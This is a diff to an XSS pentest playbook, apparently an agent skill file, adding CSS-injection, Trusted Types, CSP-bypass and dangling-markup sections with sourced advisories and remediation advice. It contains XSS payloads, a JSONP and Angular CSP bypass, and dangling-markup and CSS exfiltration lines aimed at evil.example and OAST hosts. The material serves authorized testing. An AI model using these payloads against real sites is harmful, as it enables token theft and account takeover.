@@ -1,8 +1,8 @@
 ---
 name: godmode-xss
-description: "Cross-site scripting for authorized web testing: detect and exploit reflected, stored, DOM-based, and mutation (mXSS) XSS across classic and SPA stacks. Covers context-aware payload crafting (HTML, attribute, JS, URL, CSS), DOM source→sink tracing, framework-specific sinks and bypasses (Angular sandbox/CSTI, React dangerouslySetInnerHTML, Vue v-html), sanitizer bypass (DOMPurify mXSS), CSP bypass (JSONP, strict-dynamic, DOM clobbering), dangling markup, WAF/filter evasion, and real post-exploitation beyond alert(1): cookie/token theft, session riding, and full account takeover. Load when testing any parameter, header, path, DOM sink, postMessage, or stored field that renders into a page, or when triaging suspected XSS or a sanitizer/CSP bypass."
-version: "1.1.0"
-last_verified: "2026-12-25"
+description: "Cross-site scripting for authorized web testing: detect and exploit reflected, stored, DOM-based, and mutation (mXSS) XSS across classic and SPA stacks. Covers context-aware payload crafting (HTML, attribute, JS, URL, CSS), DOM source→sink tracing, framework-specific sinks and bypasses (Angular sandbox/CSTI, React dangerouslySetInnerHTML, Vue v-html), sanitizer bypass (DOMPurify mXSS), CSP bypass (JSONP/allowlisted-CDN gadgets, base-uri, nonce reuse, strict-dynamic script gadgets, Trusted Types gaps), dangling markup, CSS injection in sanitized HTML (CSS exfiltration, hotwiring), WAF/filter evasion, and real post-exploitation beyond alert(1): cookie/token theft, session riding, and full account takeover. Load when testing any parameter, header, path, DOM sink, postMessage, or stored field that renders into a page, or when triaging suspected XSS or a sanitizer/CSP bypass."
+version: "1.2.0"
+last_verified: "2026-12-31"
 category: web
 surface: "Web application / Single-page app"
 severity: high
@@ -19,6 +19,9 @@ triggers:
   - "dompurify bypass"
   - "html injection"
   - "account takeover via xss"
+  - "dangling markup"
+  - "css injection"
+  - "trusted types"
 tags:
   - injection
   - web
@@ -33,8 +36,11 @@ cwe:
   - CWE-116
 owasp:
   - "A03:2021"
+  - "A05:2025"
   - "WSTG-CLNT-01"
   - "WSTG-INPV-01"
+  - "WSTG-INPV-02"
+  - "WSTG-CONF-12"
 capec:
   - CAPEC-63
   - CAPEC-588
@@ -52,6 +58,9 @@ related:
   - godmode-ssrf
   - godmode-rce
   - godmode-sqli
+  - godmode-dom-vulns
+  - godmode-clickjacking
+  - godmode-cors
 authorization: required
 sources:
   - title: "PortSwigger Web Security Academy — Cross-site scripting"
@@ -89,7 +98,7 @@ sources:
     kind: talk
   - title: "PortSwigger Research — HyperText Mischief Language (15-sanitizer mXSS survey, Gareth Heyes)"
     url: "https://portswigger.net/research/hypertext-mischief-language"
-    date: "2025-12"
+    date: "2026-12"
     kind: research
   - title: "PortSwigger Research — Scalable Vector Grief (SVG-based XSS)"
     url: "https://portswigger.net/research/scalable-vector-grief"
@@ -107,8 +116,31 @@ sources:
     url: "https://portswigger.net/research/blind-trust-stealing-credentials-through-csp"
     date: "2026-11"
     kind: research
-  - title: "PortSwigger Daily Swig — DOMPurify mXSS via MathML namespace confusion"
-    url: "https://portswigger.net/daily-swig/dompurify-mutation-xss-bypass-achieved-through-mathml-namespace-confusion"
+  - title: "PortSwigger Research — CSS: the bomb inside your inbox (Gareth Heyes)"
+    url: "https://portswigger.net/research/css-the-bomb-inside-your-inbox"
+    date: "2026-08-06"
+    kind: research
+  - title: "PortSwigger Research — DOM Invader v3"
+    url: "https://portswigger.net/research/dom-invader-v3"
+    date: "2026-12-11"
+    kind: tool
+  - title: "DOMPurify advisory GHSA-hrxw-jjj6-2g2j — SAFE_FOR_TEMPLATES nested-form bypass (CVE-2026-144292)"
+    url: "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j"
+    date: "2026-12"
+    kind: advisory
+  - title: "PortSwigger Research — Top 10 web hacking techniques of 2024 (Mizu, DOMPurify bypasses and fixes, #5)"
+    url: "https://portswigger.net/research/top-10-web-hacking-techniques-of-2024"
+    date: "2025-02"
+    kind: research
+  - title: "PortSwigger Web Security Academy — Dangling markup injection"
+    url: "https://portswigger.net/web-security/cross-site-scripting/dangling-markup"
+    kind: docs
+  - title: "web.dev — Mitigate XSS with a strict Content Security Policy"
+    url: "https://web.dev/articles/strict-csp"
+    kind: docs
+  - title: "Sonar — Encoding differentials: why charset matters (ISO-2022-JP)"
+    url: "https://www.sonarsource.com/blog/encoding-differentials-why-charset-matters/"
+    date: "2024-07"
     kind: research
   - title: "Sonar — mXSS: the vulnerability hiding in your code"
     url: "https://www.sonarsource.com/blog/mxss-the-vulnerability-hiding-in-your-code/"
@@ -263,6 +295,19 @@ When you can inject HTML but not `<script>`/event handlers (markdown renderers, 
 <form id="x"><input name="attributes"></form>
 ```
 
+Deeper DOM-only work (postMessage origin checks and `targetOrigin` leaks, clobbering gadget catalogues, DOM Invader v3 clobbering scans) lives in `godmode-dom-vulns`.
+
+### CSS injection in sanitized HTML (no script needed)
+
+Sanitizers and webmail filters often allow `<style>` or `style=` while blocking script. Gareth Heyes' "CSS: the bomb inside your inbox" (PortSwigger Research, 2026-08-06) shows how far that goes:
+
+- **Attribute-selector exfiltration:** nested `a[href^="..."]` / `[href*="..."]` rules with `background:url(//<id>.oast.site/?p=...)` leak a token in chunks (demonstrated on a login-link token).
+- **Exfiltration without external requests:** a font-height oracle (`@font-face` + `unicode-range` + `descent-override`) combined with `@keyframes` and `if(style())` selects which off-screen link is visible, so the victim's own click carries the data.
+- **CSS hotwiring:** a full-screen `:before`/`:after` (`position:fixed; width:100%; height:100%; content:" "`) inherits the host element's click handler, so any click fires a hidden UI action; `<label for=...>` clicks controls outside the message. Same-page UI redress, see `godmode-clickjacking`.
+- **Sanitizer and proxy differentials:** CSSOM read-back decodes escaped `@media`/`@keyframes` names into new selectors; `image-set()`, `@import` and `var()` fallbacks reach external hosts past image proxies.
+
+Test: which of `<style>`, `style=`, `position:fixed`, `:has()`, `@font-face`, `@import`, `image-set()` and `label for` survive; then prove with one OAST hit from your own message. The author's repository (github.com/portswigger/css-the-bomb-inside-your-inbox) holds the per-technique PoCs.
+
 ---
 
 ## Payload Arsenal
@@ -277,24 +322,13 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 <details open ontoggle=alert(1)>               <video><source onerror=alert(1)>
 <!-- quoted attribute, tag-breakout filtered → inject a handler -->
 " autofocus onfocus=alert(document.domain) tabindex=1 x="
-<!-- no parentheses / no spaces -->
-<svg onload=alert`1`>        <svg/onload=alert(1)>        <img/src/onerror=alert(1)>
-<!-- no "alert"/"eval" literal: build the name -->
-<svg onload="window['al'+'ert'](document.domain)">
-<img src=x onerror="top[/al/.source+/ert/.source]`1`">
 <!-- script-string context breakouts -->
 '-alert(document.domain)-'        \'-alert(1)//        </script><svg onload=alert(1)>
 <!-- URL/href context -->
 javascript:alert(document.domain)                 data:text/html,<script>alert(1)</script>
 <!-- entity-decoded inside attributes -->
 <a href="javascript&colon;alert(1)">x</a>         <a href="&#106;avascript:alert(1)">x</a>
-<!-- mXSS: foreign-content / namespace confusion the parser rewrites after sanitizer approval -->
-<math><mtext><table><mglyph><style><!--</style><img src onerror=alert(1)>
-<svg><style>&lt;img src onerror=alert(1)&gt;
-<!-- CSP bypass via JSONP on an allowlisted host -->
-<script src="https://allowed.cdn/jsonp?callback=alert(document.domain)//"></script>
-<!-- CSP: missing base-uri → hijack relative script loads -->
-<base href="//evil.example/">
+<!-- mXSS, CSP and dangling-markup shapes: see the sections above and arsenal.md §9, §12, §14 -->
 ```
 
 ---
@@ -309,16 +343,19 @@ Keep dated and sourced; refresh on every `last_verified` bump. Verify fix versio
 | 2024-09 | **CVE-2024-45801 — related nesting bypass** | DOMPurify (pre-fix branches) | Second nesting route; backporters must take both — GHSA / GitLab advisory |
 | 2025-02 | **CVE-2025-26791 — SAFE_FOR_TEMPLATES regex bypass** | DOMPurify < 3.2.4 with `SAFE_FOR_TEMPLATES` | Template-literal handling lets `${}` survive sanitization — NVD |
 | 2025-08 | **DOMino Effect — automated clobbering gadget discovery** | Sites reusing popular client libs (e.g. Google API client gadgets) | Tooling to auto-find clobbering→XSS gadgets; cites DOM-clobbering XSS CVEs — DEF CON 33 |
-| 2025-12 | **HyperText Mischief Language — 15-sanitizer mXSS survey** (Gareth Heyes) | symfony/html-sanitizer, AntiSamy, Loofah, OWASP java-html-sanitizer, HtmlSanitizer (.NET), and more across JS/PHP/Java/.NET/Python/Rust/Ruby | New mXSS via a modern HTML feature that streams a `<template>`'s content into a location marked by a processing instruction; a raw-text `<style>` reparses when moved into MathML/SVG. Verify each lib's current patch — PortSwigger Research |
-| 2024–2025 | **DOMPurify mXSS via MathML/SVG namespace confusion** | DOMPurify + browsers that mutate foreign content on reserialization | Serialization of foreign content yields a live `<img onerror>` after approval; tied to CVE-2024-47875 / -45801 class — PortSwigger Daily Swig / Cure53 |
+| 2026-12 | **HyperText Mischief Language — 15-sanitizer mXSS survey** (Gareth Heyes) | symfony/html-sanitizer, AntiSamy, Loofah, OWASP java-html-sanitizer, HtmlSanitizer (.NET), and more across JS/PHP/Java/.NET/Python/Rust/Ruby | New mXSS via a modern HTML feature that streams a `<template>`'s content into a location marked by a processing instruction; a raw-text `<style>` reparses when moved into MathML/SVG. Verify each lib's current patch — PortSwigger Research |
+| 2024–2025 | **DOMPurify mXSS via MathML/SVG namespace confusion** | DOMPurify + browsers that mutate foreign content on reserialization | Serialization of foreign content yields a live `<img onerror>` after approval; CVE-2024-47875 / -45801 class. Mizu's "Exploring the DOMPurify library: Bypasses and Fixes" was #5 of PortSwigger's Top 10 of 2024 — Cure53 advisories |
+| 2026-12 | **CVE-2026-144292 — DOMPurify `SAFE_FOR_TEMPLATES` nested-form bypass** | DOMPurify < 3.5.0 with `SAFE_FOR_TEMPLATES` whose output is reparsed and compiled by a template engine | Brace fragments stay split during sanitization and join when nested `<form>` elements are reparsed via `innerHTML` — GHSA-hrxw-jjj6-2g2j |
+| 2026-08 | **CSS: the bomb inside your inbox** — CSS-only exfiltration, CSS hotwiring, CSSOM mutation, sanitizer/image-proxy bypasses | Webmail and any app rendering untrusted CSS | Gareth Heyes, PortSwigger Research 2026-08-06 (Fastmail bugs fixed; several vendors disputed) |
+| 2026-12 | **DOM Invader v3** (Burp 2026.12.2) — rewritten; DOM clobbering, HTML-attribute gadget and URL-parameter scans; "Defences" verdict from CSP/Trusted Types; postMessage on BroadcastChannel/MessagePort/workers; command API for agents | DOM XSS triage | PortSwigger Research 2026-12-11 |
 | ongoing | **Scalable Vector Grief — SVG as a persistent XSS carrier** | Apps that store/serve user SVG inline or same-origin | `<svg>` with `<script>`/`<foreignObject>`/animated `href`; inline SVG runs script in the host origin — PortSwigger Research |
-| 2026-11 | **Blind trust — stealing credentials through CSP** | Apps whose CSP `report-uri`/form handling leaks via policy | CSP itself abused to exfiltrate credentials/secrets; relevant when scripting is blocked — PortSwigger Research |
-| ongoing | **Firefox Sanitizer API (`setHTML`) bypasses** | Sites adopting the native `Element.setHTML()`/Sanitizer API as a DOMPurify replacement | Native sanitizer is not automatically safe; parser quirks still mutate — PortSwigger Research |
-| ongoing | **XSS in innerHTML without `=`** | Filters that block `=` in handlers | Handler assignment achievable without an equals sign via parser tricks — PortSwigger Research |
+| 2026-11 | **Blind trust — stealing credentials through CSP** | Strict policies such as `default-src 'none'` that omit `form-action` | Scriptless credential theft through injected markup (a form posting back to the page, `<meta>` referrer/refresh tricks); `form-action` does not fall back to `default-src` — PortSwigger Research |
+| 2022-06 (historical) | **Firefox Sanitizer API bypass** (SVG `<use href>`) | The old, pre-standard Firefox Sanitizer API, fixed 2022 | Useful background only. The standardised `Element.setHTML()` now ships in Firefox (148) and Chromium, not Safari: test it on its own merits — PortSwigger Research |
+| 2026-11 | **XSS in innerHTML without `=`** (Masato Kinugawa) | Filters that block `=` | The customizable-select `<selectedcontent>` element clones markup so SVG script runs from an injection with no `=`; Chromium fixed per the post — PortSwigger Research |
 | ongoing | **CSP bypass via DOM clobbering** | `script-src` relying on a var the page reads for nonces/base | Clobber the config the loader trusts — PortSwigger research |
 | ongoing | **Framework-gadget CSP bypass** (Angular/Vue/etc. on allowlist) | `unsafe-eval` or an allowlisted framework host | Trusted framework interprets injected markup as code — PortSwigger "Abusing JS frameworks" |
 
-If you cannot confirm an exact CVE/fix version, cite the technique and the vendor advisory rather than guessing a number. The DOMPurify CVEs (`2024-47875`, `2024-45801`, `2025-26791`) are all "upgrade to the latest build" fixes — report the exact `DOMPurify.version`.
+If you cannot confirm an exact CVE/fix version, cite the technique and the vendor advisory rather than guessing a number. The DOMPurify CVEs (`2024-47875`, `2024-45801`, `2025-26791`, `2026-144292`) are all "upgrade to the latest build" fixes — report the exact `DOMPurify.version`.
 
 ---
 
@@ -331,53 +368,46 @@ Each bypass is tied to the defense it defeats. The **full playbook** — exhaust
 | WAF signature on `<script>`/`alert`/`on*=` | tagless/attributeless vectors, keyword-build, entity/encoding, case toggle, exotic tags (`<details ontoggle>`, `<marquee onstart>`) |
 | HTML sanitizer (DOMPurify et al.) | mXSS via foreign-content/namespace confusion + browser reserialization; version-specific gadget |
 | CSP `script-src` allowlist | JSONP on an allowlisted host; framework gadget; `strict-dynamic` trust propagation |
-| CSP without `base-uri`/`object-src` | `<base href>` relative-script hijack; `<object data="javascript:">` |
+| CSP without `base-uri` | `<base href>` relative-script hijack (`object-src` gaps mattered for plugins, now historical) |
 | CSP nonce-based | DOM-clobber the config that supplies the nonce/loader; predictable/reused nonce |
-| Scripting fully blocked | dangling-markup injection to exfil CSRF tokens/secrets; CSP-report exfil |
+| Scripting fully blocked | dangling markup, CSS exfiltration, injected forms where `form-action` is missing |
+| Trusted Types enforced | find a sink outside TT coverage (`javascript:` navigation, `setAttribute` on non-TT attrs, server-side HTML) or a permissive/default policy that returns its input |
 
 ### Filter evasion (character/keyword blocks)
 
-```html
-<!-- no parentheses -->
-<svg onload=alert`1`>
-<!-- no 'alert'/eval keyword: build from strings -->
-<svg onload="window['al'+'ert'](document.domain)">
-<img src=x onerror="top[/al/.source+/ert/.source](1)">
-<!-- case + unusual tags/attrs -->
-<SvG/OnLoAd=alert(1)>  <details open ontoggle=alert(1)>  <marquee onstart=alert(1)>
-<!-- encoding: HTML entities decode inside attributes -->
-<a href="javascript&colon;alert(1)">x</a>
-<a href="&#106;avascript:alert(1)">x</a>
-<!-- whitespace/newline splits (handlers accept tab/newline/FF) -->
-<img src=x onerror="&#9;alert(1)">
-```
+No-parentheses (`<svg onload=alert`1`>`), name-building (`window['al'+'ert']`), case toggling, rare tags (`<details open ontoggle>`), attribute entities (`javascript&colon;`) and whitespace splits are in [bypasses](bypasses.md) §1 and [arsenal](arsenal.md) §5-6; cross-surface WAF evasion is in `godmode-waf-bypass`.
 
-### CSP bypass (what runs even after injection)
+### CSP bypass and dangling markup (what runs, or leaks, after injection)
 
-Fingerprint the policy first (`Content-Security-Policy` header or `<meta>`), then pick the gap:
+Fingerprint the policy first (`Content-Security-Policy` header or `<meta>`; WSTG-CONF-12 covers CSP review), then pick the gap:
 
 ```text
-# 1. Missing/weak directives
-object-src not set + plugins allowed  -> <object data="javascript:...">
-base-uri not set + nonce'd scripts    -> <base href=//evil> hijacks relative script loads
-# 2. Allowlisted host hosts a JSONP endpoint => inject a <script src> to it with a callback
+# 1. Allowlist policies: any allowlisted host that serves JSONP, a callback API or user content
 <script src="https://allowed.cdn/jsonp?callback=alert(document.domain)//"></script>
-# 3. 'strict-dynamic' => if you can inject into an ALREADY-trusted script's input, it propagates trust
-# 4. 'unsafe-eval' present => template/gadget-based execution (Angular CSTI, library sinks)
-# 5. DOM clobbering the var that supplies the nonce/base/loader config (see above)
+# 2. Allowlisted CDN that hosts an old framework (Angular 1.x on a cdnjs-style allowlist) -> CSTI gadget
+<script src="https://allowed.cdn/angular.js/1.x/angular.min.js"></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>
+# 3. base-uri missing + nonced/relative scripts -> <base href=//evil.example/> hijacks relative loads
+# 4. Nonce reused across responses (cached page, static nonce) -> reuse it in <script nonce=...>
+#    (browsers hide the nonce attribute from DOM/CSS reads, so you must see it in the raw response)
+# 5. 'strict-dynamic': host allowlists are ignored, but scripts created by a TRUSTED script are trusted ->
+#    inject data that a trusted loader turns into a script (data-src, config objects, DOM clobbering)
+# 6. 'unsafe-eval' -> template/framework gadgets; 'unsafe-inline' without nonce/hash -> plain inline
+# 7. Report-Only header -> nothing is enforced
 ```
 
-The reliable modern wins are: an in-scope **JSONP** or Angular/library host on the allowlist, a missing **`base-uri`/`object-src`**, or **DOM clobbering** a value the trusted loader consumes. Full set in `godmode-waf-bypass`.
+The usual wins in current targets: a JSONP or old-framework host on the allowlist, a missing `base-uri`, a reused nonce on a cached page, or a script gadget under `strict-dynamic`. `object-src` routes depended on plugins (Flash ended in 2020) and are historical; keep `object-src 'none'` in remediation anyway. Trusted Types (Baseline across Chrome, Firefox and Safari since 2026) block string-to-sink DOM XSS when enforced: look for sinks it does not cover and for a permissive default policy.
 
-### Dangling markup injection (when scripting is fully blocked by CSP)
-
-Exfiltrate data (CSRF tokens, secrets in the DOM) without executing JS by injecting an unterminated attribute that swallows page markup up to the next quote into a request to your server:
+When scripting is fully blocked, leak instead of execute (also CSS injection above; full matrix in [bypasses](bypasses.md) §3):
 
 ```html
-<!-- everything from here to the next ' is sent to evil.example as the img URL -->
-<img src='//evil.example/log?x=
-<!-- or via a dangling <a>/<form> when img-src CSP blocks it -->
-<form action='//evil.example/log'><input name=x value='
+<!-- Dangling markup: everything up to the next ' goes to your server as part of the URL -->
+<img src='//<id>.oast.site/log?x=
+<!-- Chrome blocks resource URLs that contain both a raw newline and "<" (PortSwigger Academy), so when
+     the swallowed markup spans lines use a navigation that leaks instead: -->
+<a href='//<id>.oast.site/log?x=          <!-- needs a click -->
+<base target='                            <!-- classic window.name leak on the next navigation; verify per browser -->
+<!-- form-action missing (it does NOT fall back to default-src): an injected form posts page data out -->
+<form action='//<id>.oast.site/log'><button>Continue</button><textarea name=x>
 ```
 
 ---
@@ -415,7 +445,8 @@ For the report, capture: the vulnerable request/response showing the reflection/
 - **Context-aware output encoding** at every sink — HTML-entity-encode in HTML/attribute context, JS-string-encode in script context, URL-encode in URL context. Use the framework's auto-escaping and never bypass it.
 - **Avoid raw-HTML sinks.** No `innerHTML`/`v-html`/`dangerouslySetInnerHTML`/`[innerHTML]`/`bypassSecurityTrust*` on user data. Where HTML must be rendered, sanitize with an up-to-date **DOMPurify** (pin a current version; the CVEs above are "upgrade" fixes) and keep it patched.
 - **Adopt Trusted Types** (`Content-Security-Policy: require-trusted-types-for 'script'`) to make dangerous DOM sinks throw unless input passes a policy — this structurally kills most DOM XSS.
-- **Strict CSP as defense-in-depth:** nonce-based `script-src` with `'strict-dynamic'`, plus explicit `object-src 'none'` and `base-uri 'none'`; do not allowlist hosts that serve JSONP/user content.
+- **Strict CSP as defense-in-depth:** nonce- or hash-based `script-src` with `'strict-dynamic'`, plus explicit `object-src 'none'`, `base-uri 'none'` and `form-action 'self'`; generate a fresh nonce per response (never on cached pages); do not allowlist hosts that serve JSONP/user content (web.dev strict CSP guide).
+- **Untrusted CSS:** render user HTML in a sandboxed iframe, strip `position:fixed`, `@import`, `@font-face` and remote `url()`/`image-set()`, and restrict `:has()`-style selectors (Heyes, 2026-08).
 - **Cookies `HttpOnly` + `Secure` + `SameSite`**; keep tokens out of JS-readable storage where possible.
 - **Validate `postMessage` origins** and `targetOrigin`; validate `javascript:`/`data:` out of URL bindings.
 
@@ -449,14 +480,20 @@ dalfox url 'https://target/?q=FUZZ'      python3 xsstrike.py -u 'https://target/
 
 ## Key References
 
-- CWE-79 (XSS), CWE-80, CWE-116 (improper encoding); OWASP A03:2021; WSTG-CLNT-01 / WSTG-INPV-01; CAPEC-63 / CAPEC-588; ATT&CK T1059.007, T1189.
+- CWE-79 (XSS), CWE-80, CWE-116 (improper encoding); OWASP A03:2021 / A05:2025 Injection; WSTG-CLNT-01 / WSTG-INPV-01 / WSTG-INPV-02 / WSTG-CONF-12 (CSP); CAPEC-63 / CAPEC-588; ATT&CK T1059.007, T1189.
 - PortSwigger Web Security Academy — Cross-site scripting, and the XSS cheat sheet — https://portswigger.net/web-security/cross-site-scripting
 - PortSwigger Research — Bypassing CSP via DOM clobbering; DOM clobbering strikes back — https://portswigger.net/research
 - OWASP WSTG — Testing for XSS; OWASP DOM Clobbering Prevention Cheat Sheet — https://owasp.org
 - PayloadsAllTheThings — XSS Injection — https://github.com/swisskyrepo/PayloadsAllTheThings
-- DOMPurify advisories — CVE-2024-47875, CVE-2024-45801, CVE-2025-26791 — https://github.com/cure53/DOMPurify/security/advisories
+- DOMPurify advisories — CVE-2024-47875, CVE-2024-45801, CVE-2025-26791, CVE-2026-144292 — https://github.com/cure53/DOMPurify/security/advisories
 - DEF CON 33 — DOMino Effect (DOM clobbering gadget discovery, 2025)
-- PortSwigger Research — HyperText Mischief Language (2025 15-sanitizer mXSS survey), Scalable Vector Grief, Bypassing Firefox's HTML Sanitizer API, XSS in innerHTML without equals, Abusing JS frameworks, Blind trust: stealing credentials through CSP — https://portswigger.net/research
+- PortSwigger Research — CSS: the bomb inside your inbox (2026-08-06) — https://portswigger.net/research/css-the-bomb-inside-your-inbox
+- PortSwigger Research — DOM Invader v3 (2026-12-11) — https://portswigger.net/research/dom-invader-v3
+- DOMPurify GHSA-hrxw-jjj6-2g2j (CVE-2026-144292) — https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j
+- PortSwigger Academy — Dangling markup injection — https://portswigger.net/web-security/cross-site-scripting/dangling-markup ; web.dev — Strict CSP — https://web.dev/articles/strict-csp
+- Sonar — Encoding differentials: why charset matters (2024-07) — https://www.sonarsource.com/blog/encoding-differentials-why-charset-matters/
+- PortSwigger Research — Top 10 web hacking techniques of 2024 — https://portswigger.net/research/top-10-web-hacking-techniques-of-2024
+- PortSwigger Research — HyperText Mischief Language (2026-12, 15-sanitizer mXSS survey), Scalable Vector Grief, Bypassing Firefox's HTML Sanitizer API, XSS in innerHTML without equals, Abusing JS frameworks, Blind trust: stealing credentials through CSP — https://portswigger.net/research
 - Sonar — mXSS: the vulnerability hiding in your code — https://www.sonarsource.com/blog/mxss-the-vulnerability-hiding-in-your-code/
 - Companion files in this skill folder: `arsenal.md` (full payloads), `bypasses.md` (full WAF/CSP/sanitizer bypasses)
 - HackTricks — XSS — https://book.hacktricks.xyz/pentesting-web/xss-cross-site-scripting
